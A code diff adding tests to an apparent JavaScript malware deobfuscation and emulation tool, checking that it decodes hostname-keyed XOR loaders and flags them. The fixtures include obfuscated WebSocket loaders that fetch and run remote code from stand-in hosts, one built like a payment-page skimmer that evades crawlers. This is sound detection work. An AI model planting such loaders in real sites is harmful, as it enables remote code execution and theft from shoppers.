@@ -229,3 +229,34 @@ test('the CLI honours --emulate-ms and reports when one native call outlasts it'
   assert.ok(Date.now() - started < 12000);
   assert.ok(report.findings.some((finding) => finding.id === 'network-request'));
 });
+
+test('supplied variables recover a hostname-keyed dynamic layer and its behavior', async () => {
+  const payload = 'new WebSocket("wss://example.net/socket").onmessage = function(e) { new Function(e.data)(); };';
+  const key = 'shop.example.test';
+  const encoded = [...payload].map((c, i) => String.fromCharCode(c.charCodeAt(0) ^ key.charCodeAt(i % key.length))).reverse().join('');
+  const source = `!function(z,t){var n=z.split('').reverse().map(function(c,i){return String.fromCharCode(c.charCodeAt(0)^t.charCodeAt(i%t.length))}).join('');new Function(n)()}(${JSON.stringify(encoded)},window.location.hostname)`;
+  const report = await analyzeWithEmulation(source, { variables: [{ name: 'window.location.hostname', value: key }, { name: 'custom.key', value: 'second' }] });
+  assert.ok(report.deobfuscated.layers.some((layer) => layer.code === payload));
+  assert.ok(report.findings.some((finding) => finding.id === 'remote-code-execution-chain'));
+  assert.ok(report.indicators.urls.includes('wss://example.net/socket'));
+  const second = await emulate('new Function("return " + JSON.stringify(custom.key))()', { variables: [{ name: 'custom.key', value: 'second' }] });
+  assert.ok(second.events.some((event) => event.code?.includes('second')));
+  await assert.rejects(emulate('', { variables: [{ name: '__proto__.x', value: 'x' }] }), /Invalid/);
+});
+
+test('a hostname-keyed payment loader is decoded and its WebSocket execution chain is reported', async () => {
+  const hostname = 'shop.example.test';
+  const endpoint = 'wss://socket.example.test';
+  const payload = `!function(w,t){if(!/bot|googlebot|crawler|spider|robot|crawling/i.test(navigator.userAgent)&&w.location.toString().includes(t)){let s=new WebSocket(${JSON.stringify(endpoint)});s.onopen=function(){s.send(${JSON.stringify(hostname)})};s.onmessage=function(e){new Function(e.data)(s)}}}(window,"payment");`;
+  const encoded = [...payload].map((character, index) => String.fromCharCode(character.charCodeAt(0) ^ hostname.charCodeAt(index % hostname.length))).reverse().join('');
+  const source = `<script>!function(z,t){!function(z){var n=function(z,t){return z.split('').map(function(z,n){return String.fromCharCode(z.charCodeAt(0)^t.charCodeAt(n%t.length))}).join('')}(z.split('').reverse().join(''),t);try{new Function(n)()}catch{}}(z)}(${JSON.stringify(encoded)},window.location.hostname);</script><noscript><style>.woocommerce-product-gallery{opacity:1!important}</style></noscript>`;
+  const report = await analyzeWithEmulation(source, { variables: [
+    { name: 'window.location.hostname', value: hostname },
+    { name: 'location.href', value: `https://${hostname}/payment` },
+  ] });
+  assert.equal(report.risk, 'critical');
+  assert.ok(report.deobfuscated.layers.some((layer) => layer.code === payload));
+  assert.ok(report.findings.some((finding) => finding.id === 'remote-code-execution-chain'));
+  assert.ok(report.emulation.events.some((event) => event.kind === 'websocket' && event.url === endpoint));
+  assert.ok(report.emulation.events.some((event) => event.kind === 'websocket-send' && event.body === hostname));
+});
